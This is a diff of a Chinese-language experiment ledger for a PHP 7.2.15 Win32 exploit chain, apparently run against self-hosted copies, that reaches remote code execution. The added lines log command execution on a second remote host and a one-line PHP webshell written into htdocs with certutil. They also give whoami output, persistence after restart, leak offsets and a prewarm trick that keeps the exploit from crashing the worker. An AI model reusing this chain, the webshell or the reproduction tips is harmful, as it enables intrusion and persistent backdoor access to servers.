@@ -1,13 +1,14 @@
 # PHP2Shell 实验总账
 
-目标：PHP 7.2.15 x86 ZTS / Apache Win32（本地 `127.0.0.1:8080` 同构建副本；历史远端 `10.1.175.238/test.php`）。
+目标：PHP 7.2.15 x86 ZTS / Apache Win32（本地 `127.0.0.1:8080` 同构建副本；远端 `EQ59@100.64.0.6` 同构建副本；历史远端 `10.1.175.238/test.php`）。
 纪律：只有新生成并可读回的结果才记为成功；调试器/已知地址的结果单独标注，不能外推到纯 HTTP 或远端。详细结论见 `docs/FINDINGS_2026-12-20.md` 与 `docs/PURE_HTTP_SHELL_2026-12-20.md`。
 
 说明：表中 `evidence/e115–e119` 与文档已随仓库提交；其余 `win/*.out.txt`、`evidence/b1_*`、`evidence/leak_*` 等为本地工作区原始日志（体积大，未提交）。
 
 ## 当前结论
 
-- **远端 shell：未取得。** 远端 `10.1.175.238` 在 2026-12-20 16:01 UTC 不可达（80/3 s 超时）；2026-12-19 05:30 UTC 曾返回 200 phpinfo。
+- **远端 shell：`[OK]`（新远端）。** `EQ59@100.64.0.6` 上用 `win/e94_chain.py --no-debugger --use-leak-h` 纯 HTTP 取得命令执行（r4 `MARKER ...\rverify b'remote-ok\r\n'`），并落盘 27 B `htdocs/z.php`，`z.php?0=system&1=whoami` 返回 `desktop-0nca0io\eq59`。关键前置：htdocs 根必须有 `trig.php`（`session_start()` 预热），否则 B1 后 worker 崩。详见 `docs/REMOTE_100_64_0_6_2026-12-21.md`。
+- **旧远端 `10.1.175.238`：未取得。** 2026-12-20 16:01 UTC 不可达（80/3 s 超时）；2026-12-19 05:30 UTC 曾返回 200 phpinfo。与本条的新远端 `100.64.0.6` 无关。
 - **本地纯 HTTP shell：`[OK]`。** `win/e94_chain.py --use-leak-h --no-debugger` 完成 A1/B1 纯 HTTP 泄漏、A2 65 MB OOM、B2 carrier，并以纯 HTTP 写入 `htdocs/z.php`。
 - **驻留入口：** `http://127.0.0.1:8080/z.php?0=system&1=<cmd>`，内容 27 B：`<?php $_GET[0]($_GET[1]);?>`；Apache 重启后仍可执行。
 
@@ -30,6 +31,13 @@
 | 2026-12-20 15:37–15:40 UTC | e115–e118 驻留 shell | `[OK]` | `whoami`/`hostname`/`cd`；Apache 重启后 `whoami` 仍成功；写 `probe.txt` 经 HTTP 读回 `shell-ok\r\n` | `evidence/e115_shell_*.bin`、`evidence/e116_after_restart_whoami.bin`、`evidence/e117_shell_call.bin`、`evidence/e118_shell_write_http.bin` |
 | 2026-12-20 16:00 UTC | e119 仓库脚本复跑 | `[OK]` | `LEAK base=0x70d90000`、`CAND_H=0x3691408`、`A2 H=0x3691408 chunk=0x3600000 off=0x91408 ref_off=0x38`、`B2 RESP 378 ... 200 OK`、`MARKER ... pverify b'verify-ok\r\n'` | `evidence/e119_pure_http_verify.txt` |
 | 2026-12-20 16:01 UTC | 远端复查 | `[recon]` | `10.1.175.238:80` TCP 3.01 s 超时；`10.1.175.254:80` 开放；本机 WLAN `10.2.65.17` | 本文件 / `docs/STATUS_2026-12-20.md` |
+| 2026-12-20 | 远端 100.64.0.6 环境一致性 | `[OK]` | `php7ts.dll` SHA256 `B5B6D2CB…3A40E08`、`php.ini` SHA256 `3B5896BB…C70C2511` 与本地相同；`.htaccess` 内容相同；phpinfo 除路径/env 外一致 | `docs/REMOTE_100_64_0_6_2026-12-21.md` §2 |
+| 2026-12-20 | 远端路径等长对照（修复前） | `[X]` | 目录搬到 40 字符路径仍 B1 后 worker 重启（`10864 → 4212`） | `evidence/remote_pidprobe2_before_trig.txt` |
+| 2026-12-20 | 本地用远端 51 个 env 变量（修复前假设对照） | `[X]` | 本地 PID `17184` 稳定存活，环境变量集合不是决定因素 | `win/env_probe.py`、`win/env_local.json`、`win/env_remote.json` |
+| 2026-12-20 | 远端补 `trig.php` 预热 | `[OK]` | `pidprobe3`：`PID0 8712` → B1 后 `8712` 稳定；B1 响应 2,925,950 B；泄漏 `hits=86`、`ht_off=971136` | `evidence/remote_pidprobe3_after_trig.txt` |
+| 2026-12-20 17:11 UTC | 远端 r4（marker） | `[OK]` | `MARKER ...\Apache24\rverify b'remote-ok\r\n'`；`B2 RESP 378` | `evidence/remote_r4_run.txt` |
+| 2026-12-20 | 远端 r5/r6（落盘 z.php） | `[OK]` | `certutil -decode c84 ..\..\htdocs\z.php` 成功；`htdocs/z.php` 27 B = `<?php $_GET[0]($_GET[1]);?>` | `evidence/remote_r5_run.txt`、`evidence/remote_r6_run.txt` |
+| 2026-12-20 | 远端驻留 shell 读回 | `[OK]` | `z.php?0=system&1=whoami` → `desktop-0nca0io\eq59`；`hostname` → `DESKTOP-0NCA0IO`；`echo zprobe>zprobe.txt` 成功 | `docs/REMOTE_100_64_0_6_2026-12-21.md` §5、`win/zverify.py` |
 
 ## 失败归因（可复用）
 
@@ -39,6 +47,7 @@
 4. **flush 配置必须在根 `.htaccess` 且与 A1 形状配套。** 否则要么泄漏发不出去，要么 A1 悬垂 `PS(id)` 丢失，要么 `+0x11286` 断言。
 5. **B2 命令副作用有竞态。** worker 执行命令后仍会在 `+0xf825` 崩溃；必须核对目标文件时间戳/内容。
 6. **每次失败保留原始日志与参数，不覆盖旧证据。**
+7. **远端复现前先核对“预热形状”。** `remote_shape.start_httpd()` 探活 `GET /trig.php` 会执行 `session_start()`；远端 htdocs 缺 `trig.php` 时探活 404，A1 成为 worker 的第一个 session 请求，B1 随后在 `zend_ini_deactivate` 崩溃（`+0x49d07`，ini entry `0xffffffff`），并因 worker 重启导致泄漏反解的 `A2_H` 失效。部署脚本必须把 `trig.php` 一并复制。
 
 ## 机器可读记录
 
